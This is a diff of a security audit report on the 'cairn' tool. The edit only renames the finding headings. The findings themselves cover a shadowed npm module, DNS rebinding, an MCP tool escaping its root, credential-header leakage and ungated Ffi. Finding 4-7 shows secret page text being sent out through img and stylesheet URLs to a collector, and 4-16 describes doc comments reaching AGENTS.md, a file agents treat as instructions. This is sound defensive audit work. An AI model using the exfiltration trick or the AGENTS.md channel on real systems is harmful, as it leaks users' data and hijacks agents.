@@ -65,7 +65,9 @@ The report below is kept as it was handed back. Only the Status column changes, 
 | 4-15 | Info | SECURITY.md | **SECURITY.md is out of date.** It still says the loader gives "no network" and that the refusal "rests on the module's own list until ... milestone 6". It doesn't describe `Net`, `Serve` or `Dom`, the server's exposure, `CAIRN_TRACE_TO`, or that `Ffi` is not gated at run time (4-6). | Fixed in 73986d3 (SECURITY.md rewritten) |
 | 4-16 | Info | crates/cairn/src/init.rs | **`cairn init --agent` copies the first paragraph of every public doc comment into `AGENTS.md`.** That file is the channel agents treat as instructions. It is fenced and the markers are defanged (tried: a ```` ``` ```` and `<!-- cairn:end -->` in a doc comment don't escape the block), so it is a low-risk channel, but a contributor's doc comment does land there. | Open |
 
-### 4-1: a pinned npm module shadowed under `node_modules/.cairn` (High)
+### A pinned npm module shadowed under `node_modules/.cairn` (High)
+
+The details of finding 4-1 in the table above.
 
 **Reproduction.** Make a project with:
 - `cairn.toml`: `[run] grant = ["Ffi"]` and `[modules] "burst" = { npm = "fake-burst", version = "1.2.3", integrity = "sha512-<88 chars>" }`;
@@ -85,7 +87,9 @@ The report below is kept as it was handed back. Only the Status column changes, 
 2. Make `check_pins` refuse any lock key or folder on disk under `node_modules/.cairn`. Better: hold every lock entry, not only pins' trees, to the key and address rules.
 3. Add a test: a shadow copy present means the pinned copy runs, or `run` refuses.
 
-### 4-2: DNS rebinding of a loopback server (High)
+### DNS rebinding of a loopback server (High)
+
+The details of finding 4-2 in the table above.
 
 **Reproduction.** Build a server with a JSON `POST /do` and a `GET /secret`, run it with `node srv.mjs --grant Serve --listen 127.0.0.1:8861`, and send the `curl` requests in the table.
 
@@ -96,7 +100,9 @@ The report below is kept as it was handed back. Only the Status column changes, 
 - Refuse a state-changing request whose `Origin` names another host.
 - Add a test with a forged `Host`, on all three.
 
-### 4-3: the MCP `test` tool leaves `--root` (Medium)
+### The MCP `test` tool leaves `--root` (Medium)
+
+The details of finding 4-3 in the table above.
 
 **Reproduction.** Make a project:
 - `outer/cairn.toml`, containing `[test] grant = ["Net"]`;
@@ -107,7 +113,9 @@ Start `cairn mcp --root outer/src/inner` and call `test {"path":"x.crn"}`. The a
 
 **What a fix has to do.** In `run_tests`, do what `fill` does: find the project the path belongs to, and refuse (or test the file alone) unless the project's root and every member are inside the root. Add a test with a root nested in a project.
 
-### 4-4: C0295 misses state behind a function value (Medium)
+### C0295 misses state behind a function value (Medium)
+
+The details of finding 4-4 in the table above.
 
 **Reproduction.**
 
@@ -126,7 +134,9 @@ This passes `cairn check`. Serving it, the second caller receives the first call
 
 **What a fix has to do.** Either treat a top-level value whose type holds a function (directly or inside a record, tuple, option, result or class) as one that can change, or follow such values to the lambdas that made them and count their touches. The same graph decides `[Tool]`. Add a corpus program for each container.
 
-### 4-5: credential headers kept across an origin change (Medium)
+### Credential headers kept across an origin change (Medium)
+
+The details of finding 4-5 in the table above.
 
 **Reproduction.** As in the table.
 
@@ -134,7 +144,9 @@ This passes `cairn check`. Serving it, the second caller receives the first call
 
 **What a fix has to do.** On an origin change, keep only an allowlist of headers that carry no credential (`accept`, `accept-language`, `content-type`, `user-agent` and so on) and drop the rest. Following the reviews' lesson, a list of names to drop will miss its neighbours. Add a test redirecting to another port with `x-api-key` and a made-up `x-whatever-token`.
 
-### 4-6: `Ffi` globals bound without a grant (Medium)
+### `Ffi` globals bound without a grant (Medium)
+
+The details of finding 4-6 in the table above.
 
 **Reproduction.** As in the table.
 
@@ -142,7 +154,9 @@ This passes `cairn check`. Serving it, the second caller receives the first call
 
 **What a fix has to do.** In the bindings, give a global binding (`from === ""`), and a global `extern class` constructor, the refusing stand-in unless `hooks.granted("Ffi")`, exactly as own modules are handled. Add a test that runs a module with a tampered `cairn.uses` and nothing granted.
 
-### 4-7: `Dom` without `Net` still reaches the network (Medium)
+### `Dom` without `Net` still reaches the network (Medium)
+
+The details of finding 4-7 in the table above.
 
 **Reproduction.** In Chromium, a page instantiates a program with `grant: ["Dom"]` and calls `Dom.Find("#secret").Text()`. It creates an `img` with `src = http://127.0.0.1:8867/leak?d=<text>` and a stylesheet `link` with `href = http://127.0.0.1:8867/css?d=<text>`, and appends both to the body. The collector receives both requests.
 
